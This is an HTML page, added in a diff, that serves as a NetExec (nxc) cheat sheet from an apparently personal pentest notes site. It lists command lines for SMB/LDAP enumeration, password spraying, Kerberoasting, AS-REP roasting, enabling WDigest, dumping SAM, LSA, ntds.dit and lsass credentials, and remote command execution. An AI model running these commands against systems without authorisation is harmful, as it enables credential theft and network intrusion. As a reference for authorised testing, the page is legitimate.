@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en-US">
+<head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>netexec | NOTES.6R3G.FR</title>
+<meta name="robots" content="index, follow">
+<meta name="description" content="Cheats navi : netexec, nxc.">
+<link rel="preload" href="/fonts/ibm-plex-mono-latin-400-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/css/main.min.a5be083a9b3714f887b5fce109e7dba2b182c11d981cd18181a9abf6581ce1df.css" integrity="sha256-pb4IOps3FPiHtfzhCefborGCwR2YHNGBgamr9lgc4d8=">
+<style>
+   
+  :root { --label-figure: "Figure"; --label-colon: ":"; }
+</style>
+
+</head>
+<body><header>
+  <div>
+    <a class="title" href="/">NOTES.6R3G.FR</a>
+  </div>
+  <div>
+    <nav>
+      <input type="checkbox" id="menu-toggle" class="menu-toggle">
+      <label for="menu-toggle" class="hamburger" aria-label="Menu">☰</label>
+      <ul class="nav-links">
+        <li><a class="menu" href="https://blog.6r3g.fr/">BLOG</a></li>
+        <li><a class="menu" href="/">NOTES</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+  <main>
+<h1 class="note-title">netexec</h1>
+<ul class="tags note-tags">
+  <li><a href="/tags/netexec/">#netexec</a></li>
+  <li><a href="/tags/nxc/">#nxc</a></li>
+</ul>
+<div class="content">
+  <aside class="note note-info" role="note">
+<p class="note-label"><strong>Info:</strong></p>
+<p>Note générée depuis <a href="https://github.com/6r3g/cheats/blob/main/netexec.cheat" target="_blank" rel="noopener"><code>netexec.cheat</code></a>, le cheat navi qui fait référence : modifiez le cheat, pas cette note.</p>
+</aside><h2 id="useful-command-lines">Useful command lines<a class="pil" href="#useful-command-lines" aria-label="Link to this section">§</a></h2><p>Enumerate hosts, network</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span>
+</span></span></code></pre></div><p>Enumerate password policy</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--pass-pol</span>
+</span></span></code></pre></div><p>Enumerate null session</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="s1">&#39;&#39;</span> <span class="l">-p</span> <span class="s1">&#39;&#39;</span>
+</span></span></code></pre></div><p>Enumerate anonymous login</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="s1">&#39;a&#39;</span> <span class="l">-p</span> <span class="s1">&#39;&#39;</span>
+</span></span></code></pre></div><p>Enumerate active sessions</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--sessions</span>
+</span></span></code></pre></div><p>Enumerate domain users</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--users</span>
+</span></span></code></pre></div><p>Enumerate users by bruteforce the RID</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--rid-brute</span>
+</span></span></code></pre></div><p>Enumerate domain groups</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--groups</span>
+</span></span></code></pre></div><p>Enumerate local groups</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--local-groups</span>
+</span></span></code></pre></div><p>Enumerate permissions on all shares</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">--shares</span>
+</span></span></code></pre></div><p>Enumerate disks on the remote target</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--disks</span>
+</span></span></code></pre></div><p>Enumerate smb target who don&rsquo;t require SMB signing</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">--gen-relay-list</span> smb_targets.txt
+</span></span></code></pre></div><p>Enumerate logged users</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--loggedon-users</span>
+</span></span></code></pre></div><p>Enable the WDigest provider and dump clear-text credentials from LSA memory.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="o">&lt;</span>user<span class="o">|</span><span class="nf">Administrator</span><span class="o">&gt;</span> -p <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--local-auth</span> <span class="l">--wdigest</span> enable
+</span></span></code></pre></div><p>Loggout user force to reconnect after enable WDigest</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">-x</span> <span class="s1">&#39;quser&#39;</span> <span class="o">&amp;&amp;</span> <span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">-x</span> <span class="s1">&#39;logoff &lt;id_user&gt;&#39;</span> <span class="l">--no-output</span>
+</span></span></code></pre></div><p>Local-auth</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">--local-auth</span>
+</span></span></code></pre></div><p>Local-auth with hash</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-H</span> <span class="nv">&lt;hash&gt;</span> <span class="l">--local-auth</span>
+</span></span></code></pre></div><p>Domain auth</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span>
+</span></span></code></pre></div><p>Kerberos auth</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">export</span> KRB5CCNAME=/tmp/ticket.ccache nxc smb <span class="nv">&lt;ip&gt;</span> <span class="l">--kerberos</span>
+</span></span></code></pre></div><p>Dump SAM</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">--sam</span>
+</span></span></code></pre></div><p>Dump SAM with local account</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">--sam</span> <span class="l">--local-auth</span>
+</span></span></code></pre></div><p>Dump LSA</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">--lsa</span>
+</span></span></code></pre></div><p>Dump ntds.dit</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">--ntds</span>
+</span></span></code></pre></div><p>Dump lsass</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">-d</span> <span class="nv">&lt;domain&gt;</span> <span class="l">-M</span> lsassy
+</span></span></code></pre></div><p>Dump lsass - with bloodhond update</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">--local-auth</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-H</span> <span class="nv">&lt;hash&gt;</span> <span class="l">-M</span> lsassy <span class="l">-o</span> BLOODHOUND=True NEO4JUSER=<span class="nv">&lt;user&gt;</span> NEO4JPASS=<span class="nv">&lt;neo4jpass&gt;</span>
+</span></span></code></pre></div><p>Password spray (user=password)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;dc-ip&gt;</span> <span class="l">-u</span> <span class="o">&lt;</span>user.txt<span class="o">&gt;</span> -p <span class="o">&lt;</span>password.txt<span class="o">&gt;</span> --no-bruteforce <span class="l">--continue-on-success</span>
+</span></span></code></pre></div><p>Password spray multiple test</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;dc-ip&gt;</span> <span class="l">-u</span> <span class="o">&lt;</span>user.txt<span class="o">&gt;</span> -p <span class="o">&lt;</span>password.txt<span class="o">&gt;</span> --continue-on-success
+</span></span></code></pre></div><p>Put file</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">--put-file</span> <span class="nv">&lt;local_file&gt;</span> <span class="nv">&lt;remote_path&gt;</span>
+</span></span></code></pre></div><p>Get file</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> smb <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span> <span class="l">--get-file</span> <span class="nv">&lt;remote_path&gt;</span> <span class="nv">&lt;local_file&gt;</span>
+</span></span></code></pre></div><p>ASREPRoast enum without authentication (hashcat 18200)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> ldap <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&#39;</span> <span class="l">--asreproast</span> ASREProastables.txt <span class="l">--kdcHost</span> <span class="nv">&lt;dc_ip&gt;</span>
+</span></span></code></pre></div><p>ASREPRoast enum with authentication (hashcat 18200)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> ldap <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--asreproast</span> ASREProastables.txt <span class="l">--kdcHost</span> <span class="nv">&lt;dc_ip&gt;</span>
+</span></span></code></pre></div><p>Kerberoasting (hashcat 13100)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> ldap <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--kerberoasting</span> kerberoastables.txt <span class="l">--kdcHost</span> <span class="nv">&lt;dc_ip&gt;</span>
+</span></span></code></pre></div><p>Unconstrained delegation (flag TRUSTED_FOR_DELEGATION)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> ldap <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--trusted-for-delegation</span>
+</span></span></code></pre></div><p>Winrm-auth</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> winrm <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="nv">&lt;password&gt;</span>
+</span></span></code></pre></div><p>Mssql password spray</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> mssql <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="o">&lt;</span>user.txt<span class="o">&gt;</span> -p <span class="o">&lt;</span>password.txt<span class="o">&gt;</span>  --no-bruteforce
+</span></span></code></pre></div><p>Mssql execute query</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> mssql <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--local-auth</span> <span class="l">-q</span> <span class="s1">&#39;SELECT name FROM master.dbo.sysdatabases;&#39;</span>
+</span></span></code></pre></div><p>Mssql execute command</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sh" data-lang="sh"><span class="line"><span class="cl"><span class="nf">nxc</span> mssql <span class="nv">&lt;ip&gt;</span> <span class="l">-u</span> <span class="nv">&lt;user&gt;</span> <span class="l">-p</span> <span class="s1">&#39;&lt;password&gt;&#39;</span> <span class="l">--local-auth</span> <span class="l">-x</span> <span class="nv">&lt;cmd&gt;</span>
+</span></span></code></pre></div></div>
+  </main><footer>
+  <div>
+    <div>
+      <br>
+      <span class="theme-info">
+        Powered by <a href="https://gohugo.io/">Hugo</a> with <a href="https://github.com/6r3g/hugo-theme-rfcish-notes">RFCish-notes</a>
+      </span>
+      <span class="copyright">6r3g © 2026 </span>
+    </div>
+  </div>
+</footer>
+
+</body>
+</html>
